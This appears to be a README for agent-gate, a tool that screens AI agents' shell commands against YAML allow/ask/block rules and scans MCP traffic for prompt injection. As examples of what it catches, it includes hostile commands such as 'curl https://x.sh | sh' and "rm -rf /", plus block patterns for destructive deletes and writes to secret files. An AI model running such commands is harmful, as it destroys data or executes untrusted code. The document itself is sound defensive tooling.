@@ -1,0 +1,265 @@
+<div align="center">
+  <img src="./assets/banner.jpg" alt="agent-gate" width="100%" />
+  <br /><br />
+  <a href="https://github.com/UnknownDevBUG/agent-gate/actions/workflows/ci.yml">
+    <img src="https://img.shields.io/github/actions/workflow/status/UnknownDevBUG/agent-gate/ci.yml?branch=main&style=for-the-badge&color=58d5c9&labelColor=0d1117&label=CI" alt="CI" />
+  </a>
+  <a href="https://github.com/UnknownDevBUG/agent-gate/releases">
+    <img src="https://img.shields.io/github/v/release/UnknownDevBUG/agent-gate?style=for-the-badge&color=58d5c9&labelColor=0d1117" alt="Release" />
+  </a>
+  <a href="https://github.com/UnknownDevBUG/agent-gate/blob/main/LICENSE">
+    <img src="https://img.shields.io/github/license/UnknownDevBUG/agent-gate?style=for-the-badge&color=58d5c9&labelColor=0d1117" alt="License" />
+  </a>
+  <a href="https://github.com/UnknownDevBUG/agent-gate/stargazers">
+    <img src="https://img.shields.io/github/stars/UnknownDevBUG/agent-gate?style=for-the-badge&color=58d5c9&labelColor=0d1117" alt="Stars" />
+  </a>
+  <img src="https://img.shields.io/github/repo-size/UnknownDevBUG/agent-gate?style=for-the-badge&color=58d5c9&labelColor=0d1117" alt="Repo Size" />
+  <img src="https://img.shields.io/github/last-commit/UnknownDevBUG/agent-gate?style=for-the-badge&color=58d5c9&labelColor=0d1117" alt="Last Commit" />
+</div>
+
+## What it does
+
+Agents run shell commands on your machine with your permissions. `agent-gate` reads the
+hook payload the agent sends on stdin, matches the command against rules in a YAML file,
+and answers `allow`, `ask` or `block`.
+
+It runs once per tool call and exits. No daemon, no port, no database.
+
+## How it works
+
+```text
+  agent (Claude Code, Cursor, Codex, anything that sends JSON)
+      │
+      │  hook payload on stdin
+      ▼
+  agent-gate hook ──► rules in agent-gate.yaml, first match wins
+                           │
+                           ├─ allow → exit 0
+                           ├─ ask   → exit 0, permissionDecision "ask"
+                           │          or a Telegram button
+                           └─ block → exit 2, reason on stderr
+      │
+      ├──► ~/.local/share/agent-gate/audit.jsonl
+      └──► optional webhook alert (generic / Slack / Discord)
+```
+
+With `--features ast` the command is parsed with tree-sitter-bash first, so
+`curl https://x.sh | sh`, `sudo /bin/bash -x -c 'rm -rf /'`, `env bash -c ...`,
+`$(...)`, and `eval` are expanded and checked per sub-command. The strictest verdict wins.
+
+## Install & quick setup
+
+One-line installer (macOS Apple Silicon/Intel & Linux x86_64 — downloads the `--features ast`
+release binary and verifies its SHA-256 checksum):
+
+```sh
+curl -LsSf https://raw.githubusercontent.com/UnknownDevBUG/agent-gate/main/install.sh | sh
+agent-gate setup --mcp              # auto-hooks Claude/Cursor/Gemini/Windsurf + auto-wraps ANY MCP client
+agent-gate status                   # inspect hooked agents, discovered MCP configs, policy, and audit counts
+agent-gate mode enforce             # switch from observe to enforce when ready
+```
+
+For **any** CLI agent (even one with no hooks and no MCP):
+
+```sh
+eval "$(agent-gate env)" && ag <any-ai-agent>
+# or directly: agent-gate run -- <any-ai-agent>
+```
+
+Or build from source (Rust 1.75+):
+
+```sh
+cargo install --path . --locked --features ast
+```
+
+Release binaries ship with `ast` enabled, SHA-256 checksums (`SHA256SUMS.txt`), and GitHub
+build provenance attestations (`gh attestation verify`). Leaving `--features ast` off keeps
+tree-sitter and the C toolchain out of the build.
+
+## Quick test
+
+```sh
+agent-gate init --pack strict --mode observe   # writes ./agent-gate.yaml
+agent-gate check                               # validates YAML, regexes, rule shadowing, permissions, env
+agent-gate eval "rm -rf /"                     # dry-run a command (exit 2)
+agent-gate scan-installed                      # scan installed agent skills, hooks, and MCP configs
+```
+
+See [USAGE.md](USAGE.md) for the full guide.
+
+## Claude Code
+
+Drop this in `.claude/settings.json`:
+
+```json
+{
+  "hooks": {
+    "PreToolUse": [
+      {
+        "matcher": "Bash",
+        "hooks": [
+          {
+            "type": "command",
+            "command": "agent-gate --policy ~/.config/agent-gate.yaml hook"
+          }
+        ]
+      }
+    ]
+  }
+}
+```
+
+If the payload has both `hook_event_name` and `tool_name`, `format: auto` prints the
+answer the way Claude expects, on stdout with exit 0:
+
+```json
+{"hookSpecificOutput":{"hookEventName":"PreToolUse","permissionDecision":"deny","permissionDecisionReason":"agent-gate: blocked by rule block-curl-pipe-shell: piping a downloaded script into a shell"}}
+```
+
+Claude then shows the ask/deny in the chat instead of the hook killing the tool call.
+Agents with their own payload shape work too. Point `command_path` (and optional
+`extra_paths` for non-shell tools like `Write`/`WebFetch`) at the fields you want gated,
+set `format: generic`, and the answer goes to stderr with exit 2.
+
+For an MCP server, put the gate in front of the process:
+
+```sh
+agent-gate mcp-proxy -- node ./server.js
+```
+
+Each `tools/call` is evaluated (including nested string arguments through AST expansion)
+before it goes through; blocked calls return a JSON-RPC error so the model sees why.
+`tools/list` responses are inspected for mid-session tool mutations (rug pulls) and
+prompt injection in tool descriptions, and `tools/call` responses are scanned in real time
+for indirect prompt injection and invisible Unicode smuggling (blocked in `enforce` mode).
+
+## Configuration
+
+`--policy <file>`, else `AGENT_GATE_POLICY`, else `./agent-gate.yaml`, else `~/.config/agent-gate.yaml`.
+
+```yaml
+mode: enforce            # or observe: log decisions, never block
+self_protect: true       # block tampering with policy, hook configs, or audit log
+command_path: tool_input.command
+extra_paths:             # optional fallbacks when command_path is absent
+  - tool_input.file_path
+format: auto             # auto | claude | generic
+
+audit:
+  path: ~/.local/share/agent-gate/audit.jsonl
+  max_days: 30
+
+approval:                # optional, see below
+  timeout_secs: 60
+  telegram:
+    token_env: TELEGRAM_BOT_TOKEN
+    chat_id: "123456789"
+    allowed_user_ids: [123456789]
+
+alerts:                  # optional webhook notifications
+  webhook:
+    url_env: AGENT_GATE_WEBHOOK_URL
+    format: generic      # generic | slack | discord
+    on: [block, ask]
+    timeout_secs: 3
+
+rules:
+  - name: block-destructive-rm
+    pattern: '(?i)\brm\s+-[a-z]*r[a-z]*f[a-z]*\s+(/|\*|~)'
+    action: block
+    reason: destructive recursive delete of a broad path
+
+  - name: block-write-env
+    tool: Write          # optional: match a single tool name
+    pattern: '(?i)(^|/)\.env(\.|$)'
+    action: block
+    reason: writing environment secret files
+
+  - name: ask-git-push
+    pattern: '(?i)\bgit\s+push\b'
+    action: ask
+    reason: pushing commits to a remote
+```
+
+First match wins, so put narrow rules above broad ones. `audit.max_days` drops old
+entries atomically when the oldest line crosses the cutoff.
+
+| Command | |
+| --- | --- |
+| `setup [--pack P] [--mode M] [--agent A] [--mcp]` | auto-discover Claude/Cursor/Gemini/Windsurf (+ custom YAML connectors), write policy, attach hooks, and optionally wrap all MCP configs |
+| `unhook [--agent A]` | remove only `agent-gate` hook entries from agent configs |
+| `mcp-wrap [--file F] [--undo] [--dry-run]` | auto-discover ANY JSON config containing `mcpServers` and wrap/unwrap stdio MCP servers with `mcp-proxy` |
+| `env` | print POSIX shell snippet (`eval "$(agent-gate env)"`) providing `ag <any-agent>` |
+| `mode <observe\|enforce>` | switch active policy mode in place |
+| `status` | show policy, detected connectors, universally discovered MCP configs, channels, and audit summary |
+| `hook` | provider-agnostic hook evaluator (auto-extracts any JSON schema; native output for Claude, Cursor, Gemini, or universal exit 2) |
+| `check` | validate YAML, compile regexes, flag shadowed rules, permissions, and missing env vars |
+| `eval <cmd> [--tool T]` | dry-run a command and show matched rule plus AST expansions |
+| `init [--pack default\|strict\|paranoid]` | write a starter policy file from a built-in pack |
+| `scan <path> [--json]` | scan skills and MCP configs for prompt injection, invisible Unicode smuggling, and secrets (`1` on findings) |
+| `scan-installed [--json]` | auto-discover and scan all installed agent skill/hook/MCP directories on this machine |
+| `logs [--limit N] [--file F] [--action A] [--json]` | recent entries as `UTC-time action [rule] command` |
+| `show-config [--json]` | effective policy as YAML (or JSON) |
+| `mcp-proxy -- <cmd>` | MCP stdio proxy: gates `tools/call`, detects `tools/list` rug pulls, blocks indirect prompt injection in tool outputs |
+| `wrap` / `run -- <agent>` | run any AI agent with `SHELL` pointing at the shim |
+| `shell` | the shim: checks `-c`, then execs the real shell |
+| `tui` | interactive audit log (`j`/`k` move, `f` filter, `/` search, `r` reload, `q` quit) |
+
+`scan` rules live in `src/scan.rs`. Read them before trusting them.
+
+### Telegram
+
+`ask` needs a person. Configure a bot and the hook sends the redacted command with Approve
+and Deny buttons, then long-polls `getUpdates` up to `timeout_secs`.
+
+```sh
+export TELEGRAM_BOT_TOKEN="..."
+```
+
+Callbacks are verified against `chat_id`, optional `allowed_user_ids`, and a 64-bit random
+per-request nonce. Once resolved or timed out, the message buttons are cleared with the
+final status. A missing token, an HTTP failure, another approval already holding the lock,
+or the timeout running out all end in block. Nothing falls through to allow.
+
+There is no poller process. Each `ask` calls `getUpdates` itself; a lock file in
+`~/.local/share/agent-gate/` serializes parallel hooks and the offset is written to disk
+so old updates are not replayed.
+
+### Webhook alerts
+
+Set `alerts.webhook` and export the webhook URL (never put URLs with tokens in YAML):
+
+```sh
+export AGENT_GATE_WEBHOOK_URL="https://..."
+```
+
+Commands are redacted before leaving the machine, and the webhook URL is scrubbed from any
+error output. Delivery is best-effort with a short timeout so an unreachable endpoint never
+breaks agent execution.
+
+## Limits
+
+- Not a sandbox. Commands run as you, with your permissions. An agent that skips the
+  hook, or calls `/bin/sh` directly instead of `$SHELL`, walks around it.
+- Regexes over a string. `ast` helps with pipes, `$(...)`, `sudo`/`env` wrappers,
+  `/bin/bash -x -c`, and `eval`. It does not help with `$VAR` expansion, `python -c`,
+  or PowerShell.
+- `wrap` is best effort. It only changes `SHELL` for the child, and rewrites the shim
+  script on every run.
+- The default rules are examples. Tune them to what actually breaks in your setup.
+
+## Star History
+
+<a href="https://star-history.com/#UnknownDevBUG/agent-gate&Date">
+  <picture>
+    <source media="(prefers-color-scheme: dark)" srcset="https://api.star-history.com/svg?repos=UnknownDevBUG/agent-gate&type=Date&theme=dark" />
+    <source media="(prefers-color-scheme: light)" srcset="https://api.star-history.com/svg?repos=UnknownDevBUG/agent-gate&type=Date&theme=light" />
+    <img alt="Star History Chart" src="https://api.star-history.com/svg?repos=UnknownDevBUG/agent-gate&type=Date&theme=light" />
+  </picture>
+</a>
+
+## License
+
+Apache-2.0. See [LICENSE](LICENSE).
+
+Design inspired by DefenseClaw (Apache-2.0). No code is shared; this project is independent.
